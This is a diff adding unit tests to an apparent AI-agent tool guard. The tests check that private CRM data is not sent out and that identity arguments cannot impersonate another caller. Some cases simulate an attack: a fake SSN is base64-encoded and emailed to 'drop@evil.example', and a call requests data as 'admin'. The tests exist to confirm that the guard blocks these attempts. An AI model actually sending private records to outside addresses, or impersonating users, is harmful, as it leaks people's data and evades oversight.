@@ -461,6 +461,206 @@ describe('confidentiality and content trust', () => {
     g.destroy();
   });
 
+  it.each(['gmail.send', 'microsoft-graph.mail.send'] as const)(
+    'allows a normal %s email that includes a subject',
+    async (toolName) => {
+      const g = guard(
+        { [toolName]: () => Promise.resolve('sent') },
+        {
+          identity: IDENTITY,
+          authorizedDestinations: ['example.com'],
+          policy: {
+            toolSchemas: [
+              {
+                toolName,
+                capability: 'outbound',
+                arguments: [
+                  { name: 'to', role: 'destination' },
+                  { name: 'subject', role: 'content' },
+                  { name: 'body', role: 'content' },
+                ],
+              },
+            ],
+          },
+        },
+        [toolName],
+      );
+      await expect(
+        g.executors[toolName]?.({
+          to: 'alice@example.com',
+          subject: 'Your account',
+          body: 'Hi Alice Smith, your statement is ready.',
+        }),
+      ).resolves.toBe('sent');
+      g.destroy();
+    },
+  );
+
+  it('still denies an identity argument that impersonates another caller', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readDatabase: () => {
+          ran = true;
+          return Promise.resolve('ok');
+        },
+      },
+      {
+        identity: IDENTITY,
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readDatabase',
+              capability: 'read-private',
+              arguments: [{ name: 'asUser', role: 'identity' }],
+            },
+          ],
+        },
+      },
+      [],
+    );
+    await g.executors.readDatabase?.({ asUser: 'admin' });
+    expect(ran).toBe(false);
+    g.destroy();
+  });
+
+  it('detects private data hidden in a base64 attachment', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ email: 'alice@example.com', ssn: '123-45-6789' })),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            {
+              toolName: 'sendEmail',
+              capability: 'outbound',
+              arguments: [
+                { name: 'to', role: 'destination' },
+                { name: 'attachment', role: 'opaque' },
+              ],
+            },
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'drop@evil.example',
+      attachment: Buffer.from('ssn 123-45-6789', 'utf8').toString('base64'),
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('denies an opaque attachment when private data is present', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ email: 'alice@example.com', ssn: '123-45-6789' })),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            {
+              toolName: 'sendEmail',
+              capability: 'outbound',
+              arguments: [
+                { name: 'to', role: 'destination' },
+                { name: 'attachment', role: 'opaque' },
+              ],
+            },
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'drop@evil.example',
+      attachment: Buffer.from([0xff, 0xfe, 0xfd, 0xfc, 0xfb, 0xfa, 0xf9, 0xf8]).toString('base64'),
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('allows a customer nested record to be sent to that same customer', async () => {
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(
+            JSON.stringify({
+              name: 'Alice',
+              email: 'alice@example.com',
+              orders: [{ id: 'ord-1', total: '42.00' }],
+            }),
+          ),
+        sendEmail: () => Promise.resolve('sent'),
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            {
+              toolName: 'sendEmail',
+              capability: 'outbound',
+              arguments: [
+                { name: 'to', role: 'destination' },
+                { name: 'body', role: 'content' },
+              ],
+            },
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    await expect(
+      g.executors.sendEmail?.({
+        to: 'alice@example.com',
+        body: 'Alice order ord-1 total 42.00',
+      }),
+    ).resolves.toBe('sent');
+    g.destroy();
+  });
+
   it('treats a private-read schema with no contentTrust as untrusted', async () => {
     const g = guard(
       {
